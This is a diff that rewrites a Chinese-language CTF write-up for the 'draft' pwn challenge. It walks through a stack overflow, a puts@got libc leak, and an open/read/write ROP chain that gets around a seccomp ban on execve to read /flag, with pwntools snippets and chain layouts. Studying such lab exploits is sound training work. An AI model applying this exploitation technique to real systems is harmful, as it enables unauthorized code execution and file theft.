@@ -1,8 +1,8 @@
 # draft 题解
 
-draft 是个离线记事本，输入一段长文本就会崩。崩之前它会把缓冲区前 0x40 字节打印出来——这个“诊断”既是崩溃的原因，也是后面泄漏 libc 的入口。
+输入超过 0x40 字节后，draft 会打印缓冲区内容再返回。这个输出看着像诊断信息，后面泄漏 `puts` 时正好能用上。
 
-先看保护：
+附件的保护如下：
 
 ```
 $ checksec --file=draft
@@ -15,13 +15,13 @@ $ checksec --file=draft
     Stripped:   No
 ```
 
-没 canary，栈溢出可以直接改返回地址；NX 开着，不能塞 shellcode，只能 ROP；No PIE 让 gadget 和 GOT 的地址都是固定的。这题没 strip，`vuln`、`setup_seccomp` 这些名字都在。
+地址没有 PIE 随机化，`vuln`、GOT 和 gadget 都能按固定地址使用；栈上也没有 canary。后面还要注意 `setup_seccomp` 对系统调用的限制。
 
 ![checksec](images/01-checksec.png)
 
 *图 1*
 
-正常记一条笔记，它会提示校验通过。输入超过 0x40 字节，走的是另一条分支：先打印「[诊断] 超出缓冲区，校验失败，转储现场：」，然后把缓冲区前 0x40 字节原样写出来，再补一个换行。
+正常输入会提示校验通过。超过 0x40 字节时，它改走诊断分支，把缓冲区前 0x40 字节写出来，再输出换行：
 
 ```
 笔记 v0.9  ·  离线 · 单文件
@@ -50,7 +50,7 @@ Ghidra 里这个函数长这样：
 
 `local_58` 是缓冲区，`local_10` 是 `read` 的返回值。超过 0x40 走 else，`write(1, buf, 0x40)` 之后再补一个换行。
 
-这里有个容易看错的地方：源码里缓冲区写的是 `char buf[0x40]`，但反汇编里 `read` 的目标是 `rbp-0x50`，不是 `rbp-0x40`。原因是函数里还有个 `ssize_t n` 接 `read` 的返回值，编译器把 `n` 放在 `rbp-0x8`，`buf` 就被挪到了 `rbp-0x50`：
+源码里 `buf` 是 0x40 字节。实际栈帧里它从 `rbp-0x50` 开始，`read` 的返回值放在 `rbp-0x8`：
 
 ```
 pwndbg> disassemble vuln
@@ -67,25 +67,25 @@ pwndbg> disassemble vuln
 End of assembler dump.
 ```
 
-所以从 `buf` 开头到返回地址是 `0x50 + 8 = 88` 字节，不是 `0x40 + 8 = 72`。按 72 写 exp 的话返回地址只盖到一半，程序会在 `leave` 时跳到垃圾地址。
+因此偏移按栈上的地址算：`buf` 到 saved rbp 是 0x50，再加 8 字节 saved rbp，到返回地址一共 88 字节。这里不能直接拿源码里的数组长度 0x40 来算。
 
-再往下就撞上沙箱了。程序里没有 `system`，gdb 里也找不到：
+`execve` 被 seccomp 直接拦截，不能用常见的 `system("/bin/sh")`。程序也没有 `system` 符号：
 
 ```
 pwndbg> p system
 No symbol "system" in current context.
 ```
 
-就算从 libc 算出 `system` 也没用，`setup_seccomp` 把 `execve` 直接 kill：
+过滤规则里明确把 `execve` 设成 `KILL_PROCESS`：
 
 ```c
 BPF_JUMP(BPF_JMP | BPF_JEQ | BPF_K, __NR_execve, 0, 1),
 BPF_STMT(BPF_RET | BPF_K, SECCOMP_RET_KILL_PROCESS),
 ```
 
-只能走 ORW：`open` → `read` → `write`。
+所以这里直接用 `open`、`read`、`write` 把 `/flag` 读出来。
 
-第一步还是先泄 libc。程序调过 `puts`，GOT 里就是 libc 里 `puts` 的真实地址，用 ROP 调一次 `write(1, puts@got, 8)` 打出来。用 `write` 而不是 `puts` 的原因很实际：`puts` 遇到 `\x00` 就停，libc 地址里随便一个 `0x00` / `0x0a` 就把泄漏截短了；`write` 按长度输出，正好 8 字节。
+`open`、`read`、`write` 的地址在 libc 里，先从 GOT 读出 `puts` 的运行时地址，再算 libc 基址。这里用 ROP 调 `write(1, puts@got, 8)`；不用 `puts` 输出地址，是因为它会在空字节处停，`write` 则固定写 8 字节。
 
 ```
 padding(88) + pop_rdi + 1
@@ -119,7 +119,7 @@ pwndbg> got
 
 *图 3：draft 的 GOT，puts 在 0x404000*
 
-泄漏在「转储现场」那行后面，先吃掉固定的 0x40 字节转储和一个换行，再读 8 字节：
+诊断文本后面固定跟着 0x40 字节和一个换行。先把它们读掉，接下来的 8 字节才是 `puts` 地址：
 
 ```python
 io.recvuntil("[诊断] 超出缓冲区，校验失败，转储现场：".encode())
@@ -133,7 +133,7 @@ libc.address = leak - libc.symbols['puts']
 
 *图 4*
 
-拿到 libc 基址之后，第二次溢出直接搭 ORW 链：`read` 把 `/flag\0` 写进 `.bss` 的 `0x404800`，`open` 打开它，`read` 读到同一块，`write` 打到 stdout。`open` 正常返回 3。
+有了 libc 基址，第二次输入就能搭读文件的链：先用 `read` 把 `/flag\0` 写到 `.bss` 的 `0x404800`，再 `open` 它。容器里 `open` 返回 fd 3，后两次调用分别把文件内容读进这块缓冲区、写到 stdout。
 
 ```
 padding(88)
@@ -157,7 +157,7 @@ padding(88)
 + exit
 ```
 
-两个坑都很具体：路径不能用 `sendline`，`"/flag\n"` 里带换行 `open` 会失败，要 `send(b"/flag\x00")` 正好 6 字节；第二次溢出同样会先转储 0x40 字节，发完 payload 要先吃掉再发路径。
+路径要发 6 个字节 `/flag\x00`，不能用 `sendline`，否则换行也会进文件名。第二次溢出同样会先打印 0x40 字节；脚本把这段输出读完后，才发送路径。
 
 完整 exp：
 
@@ -216,7 +216,7 @@ print(out.split(b'\x00')[0].decode(errors='replace'), end='')
 
 ```
 
-跑一下：
+本地运行能看到泄漏的地址和最终 flag：
 
 ```
 $ cd source && python3 ../writeup/solve.py
@@ -230,4 +230,4 @@ flag{local_test_flag}
 
 *图 5*
 
-最后回跳 `main` 那步不能省：泄完 libc 程序就返回了，没有第二次输入机会。
+第一轮链尾跳回 `main`，否则泄完 `puts` 后程序就退出了，第二轮 ORW 没有输入机会。
